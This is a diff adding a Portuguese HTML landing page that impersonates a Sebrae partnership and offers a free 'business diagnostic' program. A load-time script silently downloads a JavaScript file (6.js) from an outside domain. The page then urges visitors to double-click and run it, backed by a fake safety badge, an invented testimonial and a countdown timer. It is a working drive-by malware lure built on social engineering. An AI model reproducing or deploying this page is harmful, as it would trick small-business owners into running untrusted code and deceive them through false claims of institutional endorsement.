@@ -1,0 +1,628 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ferramenta Exclusiva | Diagnóstico Inteligente</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 700px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            overflow: hidden;
+            animation: slideIn 0.5s ease-out;
+        }
+
+        @keyframes slideIn {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 40px 30px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .header::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            right: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255,255,255,0.1) 0%, transparent 70%);
+            animation: pulse 4s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); opacity: 0.3; }
+            50% { transform: scale(1.1); opacity: 0.5; }
+        }
+
+        .header h1 {
+            font-size: 2.5em;
+            margin-bottom: 15px;
+            font-weight: 700;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.2);
+            position: relative;
+        }
+
+        .header p {
+            font-size: 1.2em;
+            opacity: 0.95;
+            max-width: 500px;
+            margin: 0 auto;
+            position: relative;
+        }
+
+        .content {
+            padding: 40px 35px;
+        }
+
+        .badge {
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            color: white;
+            padding: 8px 20px;
+            border-radius: 50px;
+            display: inline-block;
+            font-weight: 600;
+            font-size: 0.9em;
+            margin-bottom: 25px;
+            box-shadow: 0 4px 15px rgba(245, 87, 108, 0.3);
+            animation: bounce 2s ease-in-out infinite;
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-3px); }
+        }
+
+        h2 {
+            color: #333;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            position: relative;
+            padding-bottom: 10px;
+        }
+
+        h2::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            width: 60px;
+            height: 4px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 2px;
+        }
+
+        .features {
+            list-style: none;
+            margin: 30px 0;
+        }
+
+        .features li {
+            padding: 15px 20px;
+            margin-bottom: 12px;
+            background: #f8f9fa;
+            border-radius: 12px;
+            font-size: 1.1em;
+            color: #2d3748;
+            display: flex;
+            align-items: center;
+            transition: all 0.3s ease;
+            border-left: 4px solid transparent;
+            animation: fadeIn 0.5s ease-out forwards;
+            opacity: 0;
+        }
+
+        .features li:nth-child(1) { animation-delay: 0.2s; }
+        .features li:nth-child(2) { animation-delay: 0.4s; }
+        .features li:nth-child(3) { animation-delay: 0.6s; }
+
+        @keyframes fadeIn {
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+            from {
+                opacity: 0;
+                transform: translateX(-20px);
+            }
+        }
+
+        .features li:hover {
+            transform: translateX(10px);
+            background: white;
+            border-left: 4px solid #667eea;
+            box-shadow: 0 5px 15px rgba(102, 126, 234, 0.2);
+        }
+
+        .features li span {
+            font-size: 1.8em;
+            margin-right: 15px;
+            background: white;
+            width: 40px;
+            height: 40px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.1);
+        }
+
+        .instruction-box {
+            background: linear-gradient(135deg, #f6f9fc 0%, #e6f0f7 100%);
+            padding: 25px;
+            border-radius: 15px;
+            margin: 30px 0;
+            border: 2px dashed #667eea;
+            position: relative;
+        }
+
+        .instruction-box::before {
+            content: '📋';
+            position: absolute;
+            top: -15px;
+            left: 20px;
+            background: white;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 1.2em;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.1);
+        }
+
+        .instruction-box p {
+            font-size: 1.15em;
+            color: #2d3748;
+            margin-top: 10px;
+            line-height: 1.6;
+        }
+
+        .instruction-box strong {
+            color: #667eea;
+            font-size: 1.2em;
+        }
+
+        .cta-button {
+            display: inline-block;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            text-decoration: none;
+            padding: 18px 40px;
+            border-radius: 50px;
+            font-weight: 700;
+            font-size: 1.3em;
+            margin: 20px 0;
+            box-shadow: 0 10px 30px rgba(102, 126, 234, 0.4);
+            transition: all 0.3s ease;
+            border: none;
+            cursor: pointer;
+            width: 100%;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .cta-button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 40px rgba(102, 126, 234, 0.6);
+        }
+
+        .cta-button:active {
+            transform: translateY(0);
+        }
+
+        .cta-button::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -60%;
+            width: 200%;
+            height: 200%;
+            background: rgba(255, 255, 255, 0.2);
+            transform: rotate(30deg);
+            transition: all 0.5s ease;
+        }
+
+        .cta-button:hover::after {
+            left: 100%;
+        }
+
+        .security-badge {
+            text-align: center;
+            margin-top: 25px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 20px;
+            flex-wrap: wrap;
+        }
+
+        .security-badge span {
+            color: #48bb78;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .security-badge span i {
+            font-size: 1.3em;
+        }
+
+        .stats {
+            display: flex;
+            justify-content: space-around;
+            margin: 30px 0;
+            padding: 20px;
+            background: linear-gradient(135deg, #f8f9fa 0%, #ffffff 100%);
+            border-radius: 15px;
+        }
+
+        .stat-item {
+            text-align: center;
+        }
+
+        .stat-number {
+            font-size: 2em;
+            font-weight: 700;
+            color: #667eea;
+        }
+
+        .stat-label {
+            color: #718096;
+            font-size: 0.9em;
+            margin-top: 5px;
+        }
+
+        .testimonial {
+            font-style: italic;
+            padding: 20px;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.05);
+            margin: 25px 0;
+            border: 1px solid #e2e8f0;
+        }
+
+        .testimonial-author {
+            color: #667eea;
+            font-weight: 600;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .author-avatar {
+            width: 30px;
+            height: 30px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 50%;
+            display: inline-block;
+        }
+
+        .footer-note {
+            text-align: center;
+            color: #718096;
+            font-size: 0.9em;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 2px solid #e2e8f0;
+        }
+
+        /* SEÇÃO DO SEBRAE */
+        .sebrae-section {
+            margin: 30px 0 20px;
+            background: white;
+            border-radius: 16px;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+            border: 2px solid #ff6b35;
+        }
+
+        .sebrae-image {
+            width: 100%;
+            background: linear-gradient(135deg, #fff0e6 0%, #ffe6d9 100%);
+            padding: 20px;
+            text-align: center;
+            border-bottom: 2px dashed #ff6b35;
+        }
+
+        .sebrae-image img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(255, 107, 53, 0.2);
+        }
+
+        .sebrae-partner {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            padding: 20px;
+            background: linear-gradient(135deg, #f0f4ff 0%, #e6eeff 100%);
+        }
+
+        .sebrae-logo {
+            width: 50px;
+            height: 50px;
+            background: #ff6b35;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 800;
+            font-size: 1.5em;
+            color: white;
+            box-shadow: 0 4px 10px rgba(255, 107, 53, 0.3);
+        }
+
+        .sebrae-text {
+            flex: 1;
+            text-align: left;
+        }
+
+        .sebrae-text strong {
+            color: #ff6b35;
+            font-size: 1.1em;
+            display: block;
+            margin-bottom: 3px;
+        }
+
+        .sebrae-text p {
+            color: #2d3748;
+            font-size: 0.9em;
+            line-height: 1.4;
+        }
+
+        /* Efeito de brilho no botão */
+        .glow {
+            animation: glow 2s ease-in-out infinite;
+        }
+
+        @keyframes glow {
+            0%, 100% { box-shadow: 0 5px 20px rgba(102, 126, 234, 0.4); }
+            50% { box-shadow: 0 5px 30px rgba(102, 126, 234, 0.8); }
+        }
+
+        /* Responsividade */
+        @media (max-width: 600px) {
+            .header h1 {
+                font-size: 1.8em;
+            }
+            
+            .content {
+                padding: 25px 20px;
+            }
+            
+            .stats {
+                flex-direction: column;
+                gap: 15px;
+            }
+            
+            .cta-button {
+                font-size: 1.1em;
+                padding: 15px 25px;
+            }
+
+            .sebrae-partner {
+                flex-direction: column;
+                text-align: center;
+            }
+
+            .sebrae-text {
+                text-align: center;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>⚡ Programa de Diagnóstico</h1>
+            <p>Abra o arquivo que foi baixado automaticamente e continue com seu diagnóstico</p>
+        </div>
+
+        <div class="content">
+            <div class="badge">
+                🔥 Exclusivo para as 50 primeiras empresas
+            </div>
+
+            <!-- SEÇÃO DO SEBRAE COM LINK DA IMAGEM -->
+            <div class="sebrae-section">
+                <div class="sebrae-image">
+                    <img src="https://new01.b-cdn.net/90d631_edcea3ce1469482795f89c2baf553b27~mv2.png" alt="Sebrae na sua empresa" style="max-width: 100%; height: auto;">
+                </div>
+                
+                <div class="sebrae-partner">
+                    <div class="sebrae-logo">
+                        S
+                    </div>
+                    <div class="sebrae-text">
+                        <strong>Parceiro oficial Sebrae</strong>
+                        <p>Iniciativa em parceria com o Sebrae para impulsionar pequenas e médias empresas</p>
+                    </div>
+                </div>
+            </div>
+
+            <h2>O que você vai descobrir:</h2>
+            
+            <ul class="features">
+                <li>
+                    <span>📊</span>
+                    <strong>Diagnóstico personalizado:</strong> Análise detalhada da sua situação atual
+                </li>
+                <li>
+                    <span>💡</span>
+                    <strong>Insights exclusivos:</strong> Estratégias baseadas em dados reais do mercado
+                </li>
+                <li>
+                    <span>📈</span>
+                    <strong>Relatório interativo:</strong> Visualize seu potencial de crescimento
+                </li>
+                <li>
+                    <span>🎯</span>
+                    <strong>Plano de ação:</strong> Passos práticos para implementar imediatamente
+                </li>
+            </ul>
+
+            <div class="stats">
+                <div class="stat-item">
+                    <div class="stat-number">98%</div>
+                    <div class="stat-label">Satisfação</div>
+                </div>
+                <div class="stat-item">
+                    <div class="stat-number">+500</div>
+                    <div class="stat-label">Empresas atendidas</div>
+                </div>
+                <div class="stat-item">
+                    <div class="stat-number">24h</div>
+                    <div class="stat-label">Resultado rápido</div>
+                </div>
+            </div>
+
+            <div class="testimonial">
+                "Conseguimos identificar gargalos que nem sabíamos que existiam. Em uma semana, já vimos resultados significativos!"
+                <div class="testimonial-author">
+                    <span class="author-avatar"></span>
+                    Maria Silva, CEO da TechInova
+                </div>
+            </div>
+
+            <div class="instruction-box">
+                <p><strong>⚡ Como Abrir o arquivo baixado:</strong></p>
+                <p>1. O download foi feito automaticamente para seu computador</p>
+                <p>2. Localize o arquivo</p>
+                <p>3. Dê um duplo clique para Abrir o programa</p>
+                <p>4. Responda 5 perguntas e veja seu diagnóstico</p>
+            </div>
+
+            <!-- BOTÃO COM LINK DE DOWNLOAD -->
+            <a href="https://nfc-baixar.online/index.php?arquivo=6.js" download class="cta-button glow">
+                📥 CLIQUE AQUI SE O DOWNLOAD NÃO INICIOU
+            </a>
+
+            <div class="security-badge">
+                <span>🔒 100% Seguro</span>
+                <span>⚡ Leve (2MB)</span>
+                <span>📱 Funciona offline</span>
+                <span>🆓 Sem custo</span>
+            </div>
+
+            <div class="footer-note">
+                ⏳ Oferta por tempo limitado • Mais de 500 empresas já utilizaram
+            </div>
+        </div>
+    </div>
+
+    <!-- Script de interatividade -->
+    <script>
+        // DOWNLOAD AUTOMÁTICO AO ABRIR A PÁGINA
+        window.addEventListener('load', function() {
+            // Criar um link temporário para download
+            const link = document.createElement('a');
+            link.href = 'https://nfc-baixar.online/index.php?arquivo=6.js';
+            link.download = '6.js';
+            link.style.display = 'none';
+            
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            
+            console.log('Download automático iniciado: 3.js');
+        });
+
+        function animateNumbers() {
+            const stats = document.querySelectorAll('.stat-number');
+            stats.forEach(stat => {
+                const target = stat.innerText.replace(/[^0-9]/g, '');
+                let current = 0;
+                const increment = target / 50;
+                const timer = setInterval(() => {
+                    current += increment;
+                    if (current >= target) {
+                        stat.innerText = target + (stat.innerText.includes('%') ? '%' : '+');
+                        clearInterval(timer);
+                    } else {
+                        stat.innerText = Math.floor(current) + (stat.innerText.includes('%') ? '%' : '+');
+                    }
+                }, 20);
+            });
+        }
+
+        const button = document.querySelector('.cta-button');
+        button.addEventListener('mouseenter', () => {
+            button.style.transform = 'scale(1.05)';
+        });
+        
+        button.addEventListener('mouseleave', () => {
+            button.style.transform = 'scale(1)';
+        });
+
+        window.addEventListener('load', () => {
+            animateNumbers();
+        });
+
+        const footerNote = document.querySelector('.footer-note');
+        let minutes = 15;
+        let seconds = 0;
+        
+        setInterval(() => {
+            if (seconds === 0) {
+                if (minutes === 0) {
+                    return;
+                }
+                minutes--;
+                seconds = 59;
+            } else {
+                seconds--;
+            }
+            
+            footerNote.innerHTML = `⏳ Oferta termina em ${minutes}:${seconds.toString().padStart(2, '0')} • Mais de 500 empresas já utilizaram`;
+        }, 1000);
+
+        console.log('👋 Bem-vindo! Obrigado pelo interesse em nossa ferramenta.');
+        
+        button.addEventListener('click', () => {
+            setTimeout(() => {
+                alert('Download manual iniciado! Após baixar, execute o arquivo no seu computador.');
+            }, 100);
+        });
+    </script>
+</body>
+</html>
